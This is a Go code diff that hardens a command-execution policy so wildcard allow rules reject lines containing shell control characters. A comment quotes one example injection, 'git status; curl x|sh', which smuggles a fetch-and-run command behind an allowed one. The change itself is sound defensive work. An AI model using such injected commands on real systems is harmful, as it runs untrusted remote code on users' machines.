@@ -38,7 +38,9 @@ type Policy struct {
 	// Actions lists permitted action names (globs). Anything else is denied.
 	Actions []string `yaml:"actions"`
 	Exec    struct {
-		// Allow, if non-empty, restricts exec command lines to these globs.
+		// Allow, if non-empty, restricts exec command lines to these globs. A
+		// glob never admits a line with shell control characters (; & | ` $ ( ) < >
+		// or a newline): write such a command out in full to allow it.
 		Allow []string `yaml:"allow,omitempty"`
 		// Deny blocks matching command lines. Best effort: command text can be
 		// obfuscated, so rely on approvals and isolation, not on this alone.
@@ -211,6 +213,28 @@ func Match(pattern, s string) bool {
 	return strings.HasSuffix(s, parts[len(parts)-1])
 }
 
+// shellControl are characters that let a shell command line run something
+// other than what a glob like "git *" appears to allow ("git status; curl x|sh").
+const shellControl = ";&|`$()<>\n\r"
+
+// allowedExec reports whether an exec.allow rule admits the command line. A
+// wildcard rule never admits a line containing shell control characters, since
+// "*" would otherwise swallow a second command; such a line must be listed
+// exactly (no wildcard) to run. Fail-closed: a rare false deny is acceptable.
+func allowedExec(allow []string, line string) bool {
+	unsafe := strings.ContainsAny(line, shellControl)
+	for _, pat := range allow {
+		if strings.Contains(pat, "*") {
+			if !unsafe && Match(pat, line) {
+				return true
+			}
+		} else if pat == line {
+			return true
+		}
+	}
+	return false
+}
+
 func matchAny(patterns []string, s string) (string, bool) {
 	for _, p := range patterns {
 		if Match(p, s) {
@@ -231,7 +255,7 @@ func (p Policy) Evaluate(action, arg string) Decision {
 			return Decision{Deny, fmt.Sprintf("command matches exec.deny rule %q", pat)}
 		}
 		if len(p.Exec.Allow) > 0 {
-			if _, ok := matchAny(p.Exec.Allow, arg); !ok {
+			if !allowedExec(p.Exec.Allow, arg) {
 				return Decision{Deny, "command is not in the exec.allow list"}
 			}
 		}
